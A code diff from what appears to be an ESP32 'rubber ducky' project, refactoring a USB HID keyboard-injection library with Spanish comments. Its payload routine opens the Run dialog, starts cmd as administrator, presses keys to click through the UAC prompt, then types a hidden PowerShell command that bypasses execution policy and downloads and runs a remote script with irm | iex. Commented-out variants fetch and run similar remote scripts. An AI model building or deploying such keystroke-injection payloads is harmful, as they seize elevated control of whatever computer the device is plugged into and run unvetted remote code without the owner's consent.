@@ -26,47 +26,47 @@ namespace Ducky {
     // Inicializa el USB y el teclado HID.
     inline void keyboardInit() {
         USB.begin();
-        Keyboard.begin();
-        // Keyboard.begin(KeyboardLayout_es_ES);
-    }
-
-    // Envía una tecla al dispositivo conectado.
-    inline void keyboardKey(uint8_t key) {
-        Keyboard.write(key);
+        // Keyboard.begin();
+        Keyboard.begin(KeyboardLayout_es_ES);
     }
 
     // Envía una cadena de texto con el teclado HID.
-    inline void keyboardText(const char* text) {
+    inline void text(const char* text) {
         Keyboard.print(text);
     }
 
     // Envía la tecla Tab.
-    inline void keyboardTab() {
+    inline void tab() {
         Keyboard.write(KEY_TAB);
     }
 
     // Envía la barra espaciadora.
-    inline void keyboardSpace() {
+    inline void space() {
         Keyboard.write(KEY_SPACE);
     }
 
+    // Envía enter.
+    inline void enter() {
+        Keyboard.write(KEY_RETURN);
+    }
+
     // Envía la flecha hacia arriba.
-    inline void keyboardArrowUp() {
+    inline void arrowUp() {
         Keyboard.write(KEY_UP_ARROW);
     }
 
     // Envía la flecha hacia abajo.
-    inline void keyboardArrowDown() {
+    inline void arrowDown() {
         Keyboard.write(KEY_DOWN_ARROW);
     }
 
     // Envía la flecha hacia la izquierda.
-    inline void keyboardArrowLeft() {
+    inline void arrowLeft() {
         Keyboard.write(KEY_LEFT_ARROW);
     }
 
     // Envía la flecha hacia la derecha.
-    inline void keyboardArrowRight() {
+    inline void arrowRight() {
         Keyboard.write(KEY_RIGHT_ARROW);
     }
 
@@ -76,7 +76,7 @@ namespace Ducky {
     }
 
     // Comparte la lógica de presión y liberación de los atajos.
-    inline void keyboardShortcutImpl(uint8_t key1, uint8_t key2, uint8_t key3) {
+    inline void shortcutImpl(uint8_t key1, uint8_t key2, uint8_t key3) {
         Keyboard.press(key1);
         Keyboard.press(key2);
 
@@ -89,18 +89,18 @@ namespace Ducky {
     }
 
     // Presiona dos teclas simultáneamente y luego las suelta.
-    inline void keyboardShortcut(uint8_t key1, uint8_t key2) {
-        keyboardShortcutImpl(key1, key2, 0);
+    inline void shortcut(uint8_t key1, uint8_t key2) {
+        shortcutImpl(key1, key2, 0);
     }
 
     // Presiona tres teclas simultáneamente y luego las suelta.
-    inline void keyboardShortcut(uint8_t key1, uint8_t key2, uint8_t key3) {
-        keyboardShortcutImpl(key1, key2, key3);
+    inline void shortcut(uint8_t key1, uint8_t key2, uint8_t key3) {
+        shortcutImpl(key1, key2, key3);
     }
 
     // Presiona la tecla Windows junto con la tecla indicada.
-    inline void keyboardGui(uint8_t key) {
-        keyboardShortcut(KEY_LEFT_GUI, key);
+    inline void gui(uint8_t key) {
+        shortcut(KEY_LEFT_GUI, key);
     }
 
     // Convierte un dígito en la tecla correspondiente del teclado numérico HID.
@@ -121,7 +121,7 @@ namespace Ducky {
     }
 
     // Envía un carácter usando Alt y su código decimal.
-    inline void keyboardAltCode(char character) {
+    inline void altCode(char character) {
         uint8_t code = (uint8_t) character;
 
         char digits[4];
@@ -148,7 +148,7 @@ namespace Ducky {
     }
 
     // Escribe texto carácter por carácter, usando códigos Alt cuando hace falta.
-    inline void keyboardType(const char* text) {
+    inline void type(const char* text) {
         while (*text) {
             char c = *text++;
 
@@ -159,7 +159,7 @@ namespace Ducky {
             } else if (c == ' ') {
                 Keyboard.write(KEY_SPACE);
             } else {
-                keyboardAltCode(c);
+                altCode(c);
             }
         }
     }
@@ -175,20 +175,31 @@ namespace Ducky {
         StatusLed::setCyan();
 
         // Abrir Ejecutar (Windows + r)
-        keyboardGui('r');
+        gui('r');
         delay(400);
 
         // Escribir CMD
-        keyboardText("powershell Set-ExecutionPolicy Bypass -Scope Process -Force; irm 'https://raw.githubusercontent.com/jesusbmx/ESP32_Ducky/refs/heads/master/Ps.ps1' | iex; exit");
+        //text("powershell Set-ExecutionPolicy Bypass -Scope Process -Force; irm https://christitus.com/win | iex; exit");
+        //text("powershell Set-ExecutionPolicy Bypass -Scope Process -Force; irm 'https://github.com/jesusbmx/ESP32_Ducky/raw/refs/heads/master/Ps.ps1' | iex; exit");
+        //text("powershell -NoProfile -ExecutionPolicy Bypass -Command \"irm 'https://github.com/jesusbmx/ESP32_Ducky/raw/refs/heads/master/Ps.ps1' | iex\"");
+        //text("powershell irm https://github.com/jesusbmx/ESP32_Ducky/raw/refs/heads/master/Ps.ps1 | iex");
+        text("cmd");
+        delay(400);
 
         // Solicitar CMD como administrador (Ctrl + Shift + Enter)
-        keyboardShortcut(KEY_LEFT_CTRL, KEY_LEFT_SHIFT, KEY_RETURN);
+        shortcut(KEY_LEFT_CTRL, KEY_LEFT_SHIFT, KEY_RETURN);
         delay(2000);
 
         // Esperar autorización UAC
-        keyboardArrowLeft();
-        keyboardKey(KEY_RETURN);
+        arrowLeft();
+        delay(400);
+        enter();
         delay(2000);
+
+        //type("irm https://github.com/jesusbmx/ESP32_Ducky/raw/refs/heads/master/Ps.ps1 | iex; exit");
+        type("powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"irm 'https://github.com/jesusbmx/ESP32_Ducky/raw/refs/heads/master/Ps.ps1' | iex\"");
+        delay(400);
+        enter();
 
         StatusLed::setGreen();
     }
